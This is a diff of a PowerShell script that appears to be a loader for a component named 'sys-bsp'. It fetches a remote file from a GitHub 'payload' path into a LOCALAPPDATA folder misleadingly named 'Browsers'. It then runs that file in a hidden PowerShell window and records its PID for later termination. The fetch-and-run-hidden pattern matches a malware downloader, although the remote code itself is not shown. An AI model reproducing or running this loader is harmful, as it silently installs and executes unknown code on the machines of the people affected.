@@ -1,67 +1,69 @@
 
-# Global configuration
 $global:sys_bsp = "https://raw.githubusercontent.com/IzanamiiDevv/kvtzye/refs/heads/main/payload/sys-bsp.ps1"
+$global:PidDirectory = Join-Path $env:LOCALAPPDATA "Browsers"
+$global:PidFile = Join-Path $global:PidDirectory "pid.txt"
+$global:ScriptPath = Join-Path $global:PidDirectory "sys-bsp.ps1"
 
-# Directories
-$global:Root = Join-Path $env:LOCALAPPDATA "SysBSP"
-$global:Worker = Join-Path $global:Root "sys-bsp.ps1"
-
-# Unique process marker
-$global:Marker = "SYS-BSP-WORKER"
-
-# Initialize
-if (!(Test-Path $global:Root)) {
-    New-Item -ItemType Directory -Path $global:Root -Force |
+if (!(Test-Path $global:PidDirectory)) {
+    New-Item -ItemType Directory -Path $global:PidDirectory -Force |
         Out-Null
+}
+
+function Clear-PidFile {
+    if (Test-Path $global:PidFile) {
+        Remove-Item $global:PidFile -Force
+    }
 }
 
 function Activate {
 
-    # Download worker
-    Invoke-WebRequest -Uri $global:sys_bsp `
-        -OutFile $global:Worker
+    if (Test-Path $global:PidFile) {
+        $storedPid = (Get-Content $global:PidFile -Raw).Trim()
 
-    # Check for existing worker
-    $existing = Get-CimInstance Win32_Process |
-        Where-Object {
-            $_.Name -eq "powershell.exe" -and
-            $_.CommandLine -like "*$global:Marker*"
+        if (-not [string]::IsNullOrWhiteSpace($storedPid)) {
+            Write-Host "PID file already contains data. Ignoring activation."
+            return
         }
-
-    if ($existing) {
-        Write-Host "sys-bsp is already running."
-        return
     }
+    Clear-PidFile
+    
+    Invoke-WebRequest -Uri $global:sys_bsp -OutFile $global:ScriptPath
 
-    # Start worker
-    $command = "`$marker='$global:Marker'; & '$global:Worker'"
+    $process = Start-Process `
+    -FilePath "powershell.exe" `
+    -ArgumentList "-NoProfile -ExecutionPolicy RemoteSigned -File `"$global:ScriptPath`"" `
+    -WindowStyle Hidden `
+    -PassThru
 
-    Start-Process powershell.exe -ArgumentList @(
-        "-NoProfile"
-        "-Command"
-        $command
-    )
+    Set-Content -Path $global:PidFile `
+        -Value $process.Id -NoNewline
 
-    Write-Host "sys-bsp activated."
+    Write-Host "sys-bsp started. PID: $($process.Id)"
 }
 
 function Deactivate {
 
-    # Find matching subprocess
-    $workers = Get-CimInstance Win32_Process |
-        Where-Object {
-            $_.Name -eq "powershell.exe" -and
-            $_.CommandLine -like "*$global:Marker*"
-        }
-
-    if (!$workers) {
-        Write-Host "sys-bsp is not running."
+    if (!(Test-Path $global:PidFile)) {
+        Write-Host "No stored PID."
         return
     }
 
-    foreach ($worker in $workers) {
-        Stop-Process -Id $worker.ProcessId -Force
-        Write-Host "sys-bsp terminated."
+    try {
+        $targetPid = [int](Get-Content $global:PidFile -Raw)
+
+        $process = Get-Process -Id $targetPid `
+            -ErrorAction SilentlyContinue
+
+        if ($process -and $process.ProcessName -eq "powershell") {
+            Stop-Process -Id $targetPid -Force
+            Write-Host "sys-bsp terminated."
+        }
+        else {
+            Write-Host "Process not found."
+        }
+    }
+    finally {
+        Clear-PidFile
     }
 }
 
